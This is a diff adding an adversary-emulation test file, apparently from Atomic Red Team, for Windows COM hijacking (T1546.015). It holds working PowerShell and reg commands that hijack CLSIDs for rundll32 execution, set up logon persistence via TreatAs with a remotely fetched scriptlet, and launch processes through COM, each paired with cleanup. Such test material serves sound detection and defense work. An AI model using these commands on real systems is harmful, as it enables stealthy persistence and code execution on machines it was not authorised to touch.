@@ -1,0 +1,176 @@
+technique_id: T1546.015
+name: 'Event Triggered Execution: Component Object Model Hijacking'
+platform: windows
+tests:
+- name: COM Hijacking - InprocServer32
+  description: 'This test uses PowerShell to hijack a reference to a Component Object
+    Model by creating registry values under InprocServer32 key in the HKCU hive then
+    calling the Class ID to be executed via rundll32.exe.
+
+
+    Reference: https://bohops.com/2018/06/28/abusing-com-registry-structure-clsid-localserver32-inprocserver32/'
+  command: '$clsidKey = ''HKCU:\SOFTWARE\Classes\CLSID\#{clsid}''
+
+    $inprocKey = "$clsidKey\InprocServer32"
+
+    $regPath = "HKCU\SOFTWARE\Classes\CLSID\#{clsid}"
+
+    $backupFile = "$env:TEMP\T1546.015_com_hijack_backup.reg"
+
+    Remove-Item $backupFile -Force -ErrorAction Ignore
+
+    if (Test-Path $clsidKey) { reg export "$regPath" "$backupFile" /y | Out-Null }
+
+    New-Item -Path $clsidKey -Value ''#{clsid_description}'' -Force | Out-Null
+
+    New-Item -Path $inprocKey -Value "#{dllpath}" -Force | Out-Null
+
+    New-ItemProperty -Path $inprocKey -Name ''ThreadingModel'' -Value ''#{clsid_threading}''
+    -PropertyType "String" -Force | Out-Null
+
+    Start-Process -FilePath "C:\Windows\System32\RUNDLL32.EXE" -ArgumentList ''-sta
+    #{clsid}'''
+  cleanup: "$regPath = \"HKCU\\SOFTWARE\\Classes\\CLSID\\#{clsid}\"\n$backupFile =\
+    \ \"$env:TEMP\\T1546.015_com_hijack_backup.reg\"\nreg delete \"$regPath\" /f 2>&1\
+    \ | Out-Null\nif (Test-Path $backupFile) {\n  reg import \"$backupFile\" 2>&1\
+    \ | Out-Null\n  Remove-Item $backupFile -Force -ErrorAction Ignore\n}"
+  input_arguments:
+    clsid_threading:
+      description: Threading Model
+      type: string
+      default: Apartment
+    dllpath:
+      description: Path to the DLL.
+      type: string
+      default: PathToAtomicsFolder\..\ExternalPayloads\AtomicTest.dll
+    clsid:
+      description: Class ID to hijack.
+      type: string
+      default: '{B5F8350B-0548-48B1-A6EE-88BD00B4A5E7}'
+    clsid_description:
+      description: Description for CLSID
+      type: string
+      default: MSAA AccPropServices
+- name: Powershell Execute COM Object
+  description: 'Use the PowerShell to execute COM CLSID object.
+
+    Reference: https://pentestlab.blog/2020/05/20/persistence-com-hijacking/'
+  command: '$o= [activator]::CreateInstance([type]::GetTypeFromCLSID("9BA05972-F6A8-11CF-A442-00A0C90A8F39"))
+
+    $item = $o.Item()
+
+    $item.Document.Application.ShellExecute("cmd.exe","/c calc.exe","C:\windows\system32",$null,0)
+
+    '
+  cleanup: 'Get-Process -Name "*calc" | Stop-Process
+
+    '
+  input_arguments: {}
+- name: COM Hijacking with RunDLL32 (Local Server Switch)
+  description: "This test uses PowerShell to hijack a reference to a Component Object\
+    \ Model by creating registry values under InprocServer32 key in the HKCU hive\
+    \ then calling the Class ID to be executed via \"rundll32.exe -localserver [clsid]\"\
+    . \nThis method is generally used as an alternative to 'rundll32.exe -sta [clsid]'\
+    \ to execute dll's while evading detection. \nReference: https://www.hexacorn.com/blog/2020/02/13/run-lola-bin-run/\n\
+    Upon successful execution of this test with the default options, whenever certain\
+    \ apps are opened (for example, Notepad), a calculator window will also be opened."
+  command: 'New-Item -Path ''HKCU:\SOFTWARE\Classes\CLSID\#{clsid}'' -Value ''#{clsid_description}''
+
+    New-Item -Path ''HKCU:\SOFTWARE\Classes\CLSID\#{clsid}\InprocServer32'' -Value
+    "#{dll_path}"
+
+    New-ItemProperty -Path ''HKCU:\SOFTWARE\Classes\CLSID\#{clsid}\InprocServer32''
+    -Name ''ThreadingModel'' -Value ''#{clsid_threading}'' -PropertyType "String"
+
+    Start-Process -FilePath "C:\Windows\System32\RUNDLL32.EXE" -ArgumentList ''-localserver
+    #{clsid}'''
+  cleanup: Remove-Item -Path 'HKCU:\SOFTWARE\Classes\CLSID\#{clsid}' -Recurse -ErrorAction
+    Ignore
+  input_arguments:
+    clsid_threading:
+      description: Threading Model
+      type: string
+      default: Both
+    dll_path:
+      description: Path to the DLL.
+      type: string
+      default: PathToAtomicsFolder\..\ExternalPayloads\T1546.015_calc.dll
+    clsid:
+      description: Class ID to hijack.
+      type: string
+      default: '{B5F8350B-0548-48B1-A6EE-88BD00B4A5E7}'
+    clsid_description:
+      description: Description for CLSID
+      type: string
+      default: MSAA AccPropServices
+- name: COM hijacking via TreatAs
+  description: 'This test first create a custom CLSID class pointing to the Windows
+    Script Component runtime DLL. This DLL looks for the ScriptletURL key to get the
+    location of the script to execute.
+
+    Then, it hijacks the CLSID for the Work Folders Logon Synchronization to establish
+    persistence on user logon by creating the ''TreatAs'' with the malicious CLSID
+    as default value. The
+
+    test is validated by running ''rundll32.exe -sta "AtomicTest"'' to avoid logging
+    out.
+
+
+    References:
+
+
+    https://youtu.be/3gz1QmiMhss?t=1251
+
+
+    https://github.com/enigma0x3/windows-operating-system-archaeology'
+  command: 'reg add "HKEY_CURRENT_USER\SOFTWARE\Classes\AtomicTest" /ve /T REG_SZ
+    /d "AtomicTest" /f
+
+    reg add "HKEY_CURRENT_USER\SOFTWARE\Classes\AtomicTest.1.00" /ve /T REG_SZ /d
+    "AtomicTest" /f
+
+    reg add "HKEY_CURRENT_USER\SOFTWARE\Classes\AtomicTest\CLSID" /ve /T REG_SZ /d
+    "{00000001-0000-0000-0000-0000FEEDACDC}" /f
+
+    reg add "HKEY_CURRENT_USER\SOFTWARE\Classes\AtomicTest.1.00\CLSID" /ve /T REG_SZ
+    /d "{00000001-0000-0000-0000-0000FEEDACDC}" /f
+
+    reg add "HKEY_CURRENT_USER\SOFTWARE\Classes\CLSID\{00000001-0000-0000-0000-0000FEEDACDC}"
+    /f
+
+    reg add "HKEY_CURRENT_USER\SOFTWARE\Classes\CLSID\{00000001-0000-0000-0000-0000FEEDACDC}"
+    /ve /T REG_SZ /d "AtomicTest" /f
+
+    reg add "HKEY_CURRENT_USER\SOFTWARE\Classes\CLSID\{00000001-0000-0000-0000-0000FEEDACDC}\InprocServer32"
+    /ve /T REG_SZ /d "C:\WINDOWS\system32\scrobj.dll" /f
+
+    reg add "HKEY_CURRENT_USER\SOFTWARE\Classes\CLSID\{00000001-0000-0000-0000-0000FEEDACDC}\InprocServer32"
+    /v "ThreadingModel" /T REG_SZ /d "Apartment" /f
+
+    reg add "HKEY_CURRENT_USER\SOFTWARE\Classes\CLSID\{00000001-0000-0000-0000-0000FEEDACDC}\ProgID"
+    /ve /T REG_SZ /d "AtomicTest" /f
+
+    reg add "HKEY_CURRENT_USER\SOFTWARE\Classes\CLSID\{00000001-0000-0000-0000-0000FEEDACDC}\ScriptletURL"
+    /ve /T REG_SZ /d "https://github.com/redcanaryco/atomic-red-team/raw/master/atomics/T1546.015/src/TreatAs.sct"
+    /f
+
+    reg add "HKEY_CURRENT_USER\SOFTWARE\Classes\CLSID\{00000001-0000-0000-0000-0000FEEDACDC}\VersionIndependentProgID"
+    /ve /T REG_SZ /d "AtomicTest" /f
+
+
+    reg add "HKEY_CURRENT_USER\SOFTWARE\Classes\CLSID\{97D47D56-3777-49FB-8E8F-90D7E30E1A1E}"
+    /f
+
+    reg add "HKEY_CURRENT_USER\SOFTWARE\Classes\CLSID\{97D47D56-3777-49FB-8E8F-90D7E30E1A1E}\TreatAs"
+    /ve /T REG_SZ /d "{00000001-0000-0000-0000-0000FEEDACDC}" /f
+
+
+    rundll32.exe -sta "AtomicTest" '
+  cleanup: 'reg delete "HKEY_CURRENT_USER\SOFTWARE\Classes\AtomicTest" /f
+
+    reg delete "HKEY_CURRENT_USER\SOFTWARE\Classes\CLSID\{00000001-0000-0000-0000-0000FEEDACDC}"
+    /f
+
+    reg delete "HKEY_CURRENT_USER\SOFTWARE\Classes\CLSID\{97D47D56-3777-49FB-8E8F-90D7E30E1A1E}"
+    /f'
+  input_arguments: {}
